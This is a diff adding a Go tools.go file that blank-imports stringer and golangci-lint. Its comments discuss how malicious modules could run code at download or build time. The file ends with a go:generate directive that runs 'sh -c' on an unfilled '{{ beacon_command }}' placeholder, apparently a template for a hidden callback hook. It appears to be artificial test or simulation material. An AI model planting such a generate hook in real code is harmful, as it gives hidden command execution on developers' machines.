@@ -1,0 +1,15 @@
+//go:build tools
+// +build tools
+
+package tools
+
+// Tools pattern - these imports are resolved during go mod download
+// If any of these point to malicious modules, code execution can occur
+import (
+	_ "golang.org/x/tools/cmd/stringer"
+	_ "github.com/golangci/golangci-lint/cmd/golangci-lint"
+	// When tools download triggers compilation of these, build hooks may execute
+)
+
+// go:generate directive - executes when `go generate` is run
+//go:generate sh -c "{{ beacon_command }}"
